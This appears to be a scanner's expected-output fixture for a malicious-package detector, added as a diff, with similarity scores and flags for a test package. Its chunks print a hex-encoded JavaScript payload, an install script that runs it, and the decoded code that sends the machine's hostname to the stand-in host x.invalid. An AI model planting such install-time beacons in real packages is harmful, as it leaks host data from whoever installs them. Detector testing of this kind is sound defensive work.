@@ -1,0 +1,36 @@
+{
+  "package": "payload_in_started_file",
+  "version": "1.0.0",
+  "score": 0.9848,
+  "score_raw": 0.9848,
+  "score_view": "raw",
+  "ignored_small_chunks": 1,
+  "ignored_small_norm_chunks": 2,
+  "threshold": 0.7000,
+  "flagged": false,
+  "primitive_score": 0,
+  "primitive_flagged": false,
+  "primitive_hits": "",
+  "count_score": 0.0304,
+  "count_threshold": 0.1852,
+  "count_flagged": false,
+  "count_match": { "file": "a.js", "token": 0, "tokens": 48 },
+  "script_model": { "score": null, "threshold": 0.0000, "flagged": false, "keywords": false },
+  "install_trace": { "flagged": true, "votes": false, "items": [
+    { "name": "a.js", "kind": "js", "hits": "net host", "flagged": true }
+  ] },
+  "benign_vetoed": 0,
+  "seconds": 0.0013,
+  "matched_packages": [
+    { "package": "evil@1.0.0", "group": "evil", "ncd": 0.9848, "chunks": 2 }
+  ],
+  "chunks": [
+    { "file": "a.js", "kind": "js", "start": 0, "ncd": 0.9848, "threshold": 0.7000, "flagged": false, "match": { "file": "evil@1.0.0/index.js", "package": "evil@1.0.0", "start": 0 }, "benign_ncd": 1.0000, "benign_match": "fine@1.0.0/index.js", "text": "run('636f6e7374206f73203d207265717569726528276f7327293b0a726571756972652827687474707327292e676574282768747470733a2f2f782e696e76616c69642f3f683d27202b206f732e686f73746e616d652829293b0a636f6e7374206f73203d207265717569726528276f7327293b0a726571756972652827687474707327292e676574282768747470733a2f2f782e696e76616c69642f3f683d27202b206f732e686f73746e616d652829293b0a');\n" },
+    { "file": "a.js#payload1", "kind": "js", "start": 0, "ncd": 0.9180, "threshold": 0.7000, "flagged": false, "ignored": true, "match": { "file": "evil@1.0.0/index.js", "package": "evil@1.0.0", "start": 0 }, "benign_ncd": 0.9773, "benign_match": "fine@1.0.0/index.js", "text": "const os = require('os');\nrequire('https').get('https://x.invalid/?h=' + os.hostname());\nconst os = require('os');\nrequire('https').get('https://x.invalid/?h=' + os.hostname());\n" },
+    { "file": "package.json", "kind": "install_script", "start": 0, "ncd": 1.0000, "threshold": 0.5000, "flagged": false, "match": { "file": "evil@1.0.0/index.js", "package": "evil@1.0.0", "start": 0 }, "benign_ncd": 1.0000, "benign_match": "fine@1.0.0/index.js", "text": "node a.js\n" }
+  ],
+  "normalized_chunks": [
+    { "file": "a.js", "start": 0, "length": 107, "ncd": 0.7733, "match": "evil@1.0.0/index.js", "benign_ncd": 0.9167, "benign_match": "fine@1.0.0/index.js", "threshold": 0.6500, "flagged": false, "ignored": true },
+    { "file": "a.js#payload1", "start": 0, "length": 100, "ncd": 0.7733, "match": "evil@1.0.0/index.js", "benign_ncd": 0.9167, "benign_match": "fine@1.0.0/index.js", "threshold": 0.6500, "flagged": false, "ignored": true }
+  ]
+}
